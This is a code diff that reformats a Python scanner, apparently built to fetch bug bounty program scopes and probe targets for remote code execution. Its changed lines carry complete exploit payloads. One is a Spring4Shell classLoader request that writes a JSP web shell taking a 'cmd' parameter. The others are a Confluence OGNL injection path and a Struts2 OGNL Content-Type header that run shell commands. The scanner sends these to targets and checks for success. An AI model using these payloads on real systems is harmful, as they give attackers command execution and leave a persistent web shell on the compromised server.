@@ -1,5 +1,3 @@
-import asyncio
-import json
 import re
 from dataclasses import dataclass
 from datetime import datetime
@@ -89,9 +87,7 @@ class BBPRCEScanner:
             r"CVE-\d{4}-\d{4,}",
         ]
 
-    async def fetch_bbp_programs(
-        self, platform: str = None, keyword: str = None
-    ) -> List[BBPProgram]:
+    async def fetch_bbp_programs(self, platform: str = None, keyword: str = None) -> List[BBPProgram]:
         programs = []
 
         if platform and platform.lower() in self.platforms:
@@ -128,9 +124,7 @@ class BBPRCEScanner:
                         attrs = program.get("attributes", {})
                         scope = []
                         for asset in attrs.get("structured_scope", []):
-                            if asset.get("eligible_for_bounty") and asset.get(
-                                "asset_type"
-                            ) in ["URL", "WILDCARD"]:
+                            if asset.get("eligible_for_bounty") and asset.get("asset_type") in ["URL", "WILDCARD"]:
                                 scope.append(asset.get("asset_identifier", ""))
 
                         programs.append(
@@ -142,9 +136,7 @@ class BBPRCEScanner:
                                 scope=scope,
                                 out_of_scope=[],
                                 rewards={},
-                                rce_relevant=self._check_rce_relevance(
-                                    attrs.get("name", ""), scope
-                                ),
+                                rce_relevant=self._check_rce_relevance(attrs.get("name", ""), scope),
                             )
                         )
         except Exception as e:
@@ -183,9 +175,7 @@ class BBPRCEScanner:
                                 scope=scope,
                                 out_of_scope=[],
                                 rewards={},
-                                rce_relevant=self._check_rce_relevance(
-                                    program.get("name", ""), scope
-                                ),
+                                rce_relevant=self._check_rce_relevance(program.get("name", ""), scope),
                             )
                         )
         except Exception as e:
@@ -209,9 +199,10 @@ class BBPRCEScanner:
                     for program in data.get("records", []):
                         scope = []
                         for target in program.get("scope", []):
-                            if target.get("type") in ["url", "wildcard"] and target.get(
-                                "max_severity"
-                            ) in ["critical", "high"]:
+                            if target.get("type") in ["url", "wildcard"] and target.get("max_severity") in [
+                                "critical",
+                                "high",
+                            ]:
                                 scope.append(target.get("endpoint", ""))
 
                         programs.append(
@@ -223,9 +214,7 @@ class BBPRCEScanner:
                                 scope=scope,
                                 out_of_scope=[],
                                 rewards={},
-                                rce_relevant=self._check_rce_relevance(
-                                    program.get("name", ""), scope
-                                ),
+                                rce_relevant=self._check_rce_relevance(program.get("name", ""), scope),
                             )
                         )
         except Exception as e:
@@ -301,9 +290,7 @@ class BBPRCEScanner:
 
         return False
 
-    async def scan_target_for_rce(
-        self, target: str, target_type: str = "auto"
-    ) -> List[RCEFinding]:
+    async def scan_target_for_rce(self, target: str, target_type: str = "auto") -> List[RCEFinding]:
         findings = []
 
         if target_type == "auto":
@@ -355,7 +342,6 @@ class BBPRCEScanner:
 
         server = headers.get("Server", "").lower()
         powered_by = headers.get("X-Powered-By", "").lower()
-        content_type = headers.get("Content-Type", "").lower()
 
         if "apache" in server:
             stack.append("apache")
@@ -431,7 +417,7 @@ class BBPRCEScanner:
                     "cve": "CVE-2022-22965",
                     "path": "/tomcatwar.jsp",
                     "method": "POST",
-                    "data": "class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7Bc2%7Di%20if(%22j%22.equals(request.getParameter(%22pwd%22)))%7B%20java.io.InputStream%20in%20%3D%20%25%7Bc1%7Di.getRuntime().exec(request.getParameter(%22cmd%22)).getInputStream()%3B%20int%20a%20%3D%20-1%3B%20byte%5B%5D%20b%20%3D%20new%20byte%5B2048%5D%3B%20while((a%3Din.read(b))!%3D-1)%7B%20out.println(new%20String(b))%3B%20%7D%20%7D%20%25%7Bc2%7Di",
+                    "data": "class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7Bc2%7Di%20if(%22j%22.equals(request.getParameter(%22pwd%22)))%7B%20java.io.InputStream%20in%20%3D%20%25%7Bc1%7Di.getRuntime().exec(request.getParameter(%22cmd%22)).getInputStream()%3B%20int%20a%20%3D%20-1%3B%20byte%5B%5D%20b%20%3D%20new%20byte%5B2048%5D%3B%20while((a%3Din.read(b))!%3D-1)%7B%20out.println(new%20String(b))%3B%20%7D%20%7D%20%25%7Bc2%7Di",  # noqa: E501
                     "headers": {},
                 },
                 {
@@ -472,7 +458,7 @@ class BBPRCEScanner:
                 {
                     "name": "Confluence RCE (CVE-2022-26134)",
                     "cve": "CVE-2022-26134",
-                    "path": "/%24%7B%28%23a%3D%40org.apache.commons.io.IOUtils%40toString%28%40java.lang.Runtime%40getRuntime%28%29.exec%28%22id%22%29.getInputStream%28%29%2C%22utf-8%22%29%29.%28%40com.opensymphony.webwork.ServletActionContext%40getResponse%28%29.setHeader%28%22X-Cmd-Response%22%2C%23a%29%29%7D/",
+                    "path": "/%24%7B%28%23a%3D%40org.apache.commons.io.IOUtils%40toString%28%40java.lang.Runtime%40getRuntime%28%29.exec%28%22id%22%29.getInputStream%28%29%2C%22utf-8%22%29%29.%28%40com.opensymphony.webwork.ServletActionContext%40getResponse%28%29.setHeader%28%22X-Cmd-Response%22%2C%23a%29%29%7D/",  # noqa: E501
                     "method": "GET",
                 },
                 {
@@ -520,7 +506,7 @@ class BBPRCEScanner:
                     "path": "/struts2-showcase/actionChain1.action",
                     "method": "POST",
                     "headers": {
-                        "Content-Type": "%{(#_='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com.opensymphony.xwork2.ActionContext.container']).(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear()).(#context.setMemberAccess(#dm)))).(#cmd='id').(#iswin=(@java.lang.System@getProperty('os.name').toLowerCase().contains('win'))).(#cmds=(#iswin?{'cmd.exe','/c',#cmd}:{'/bin/bash','-c',#cmd})).(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true)).(#process=#p.start()).(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream())).(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.flush())}"
+                        "Content-Type": "%{(#_='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com.opensymphony.xwork2.ActionContext.container']).(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear()).(#context.setMemberAccess(#dm)))).(#cmd='id').(#iswin=(@java.lang.System@getProperty('os.name').toLowerCase().contains('win'))).(#cmds=(#iswin?{'cmd.exe','/c',#cmd}:{'/bin/bash','-c',#cmd})).(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true)).(#process=#p.start()).(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream())).(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.flush())}",  # noqa: E501
                     },
                 },
             ],
@@ -561,29 +547,22 @@ class BBPRCEScanner:
 
         return checks
 
-    async def _perform_rce_check(
-        self, client: httpx.AsyncClient, base_url: str, check: Dict
-    ) -> Optional[RCEFinding]:
+    async def _perform_rce_check(self, client: httpx.AsyncClient, base_url: str, check: Dict) -> Optional[RCEFinding]:
         try:
             url = base_url.rstrip("/") + check.get("path", "")
             method = check.get("method", "GET").upper()
             headers = check.get("headers", {})
             data = check.get("data")
             files = check.get("files")
-            params = check.get("params", {})
 
             if "payloads" in check:
                 for payload in check["payloads"]:
                     for param in check.get("parameters", ["cmd"]):
                         test_params = {param: payload}
                         if method == "GET":
-                            resp = await client.get(
-                                url, params=test_params, headers=headers, timeout=10.0
-                            )
+                            resp = await client.get(url, params=test_params, headers=headers, timeout=10.0)
                         else:
-                            resp = await client.post(
-                                url, data=test_params, headers=headers, timeout=10.0
-                            )
+                            resp = await client.post(url, data=test_params, headers=headers, timeout=10.0)
 
                         if self._check_rce_success(resp):
                             return RCEFinding(
@@ -603,18 +582,16 @@ class BBPRCEScanner:
                                 exploit_available=True,
                                 exploit_url=None,
                                 remediation="Update affected component, implement WAF rules, restrict network access",
-                                references=[
-                                    f"https://cve.mitre.org/cgi-bin/cvename.cgi?name={check['cve']}"
-                                ]
-                                if check.get("cve")
-                                else [],
+                                references=(
+                                    [f"https://cve.mitre.org/cgi-bin/cvename.cgi?name={check['cve']}"]
+                                    if check.get("cve")
+                                    else []
+                                ),
                                 discovered_at=datetime.utcnow(),
                             )
 
             if data is not None:
-                resp = await client.request(
-                    method, url, data=data, headers=headers, files=files, timeout=10.0
-                )
+                resp = await client.request(method, url, data=data, headers=headers, files=files, timeout=10.0)
                 if self._check_rce_success(resp):
                     return RCEFinding(
                         target=base_url,
@@ -628,11 +605,11 @@ class BBPRCEScanner:
                         exploit_available=True,
                         exploit_url=None,
                         remediation="Update affected component, implement WAF rules, restrict network access",
-                        references=[
-                            f"https://cve.mitre.org/cgi-bin/cvename.cgi?name={check['cve']}"
-                        ]
-                        if check.get("cve")
-                        else [],
+                        references=(
+                            [f"https://cve.mitre.org/cgi-bin/cvename.cgi?name={check['cve']}"]
+                            if check.get("cve")
+                            else []
+                        ),
                         discovered_at=datetime.utcnow(),
                     )
 
@@ -739,13 +716,9 @@ class BBPRCEScanner:
                             target_type="ip",
                             vulnerability_type=f"Exposed {rce_services[port]} Service",
                             cve_id=None,
-                            severity="high"
-                            if port in [445, 3389, 5900, 6379, 27017]
-                            else "medium",
-                            cvss_score=7.5
-                            if port in [445, 3389, 5900, 6379, 27017]
-                            else 5.3,
-                            description=f"Exposed {rce_services[port]} service on port {port} - potential for RCE via known vulnerabilities",
+                            severity="high" if port in [445, 3389, 5900, 6379, 27017] else "medium",
+                            cvss_score=7.5 if port in [445, 3389, 5900, 6379, 27017] else 5.3,
+                            description=f"Exposed {rce_services[port]} service on port {port} - potential for RCE via known vulnerabilities",  # noqa: E501
                             evidence={
                                 "port": port,
                                 "service": service,
@@ -753,7 +726,7 @@ class BBPRCEScanner:
                             },
                             exploit_available=True,
                             exploit_url=None,
-                            remediation=f"Restrict access to port {port}, enable authentication, apply security patches",
+                            remediation=f"Restrict access to port {port}, enable authentication, apply security patches",  # noqa: E501
                             references=[],
                             discovered_at=datetime.utcnow(),
                         )
@@ -821,9 +794,7 @@ class BBPRCEScanner:
         return findings
 
 
-async def scan_target_for_rce(
-    target: str, target_type: str = "auto"
-) -> List[Dict[str, Any]]:
+async def scan_target_for_rce(target: str, target_type: str = "auto") -> List[Dict[str, Any]]:
     scanner = BBPRCEScanner()
     findings = await scanner.scan_target_for_rce(target, target_type)
     return [
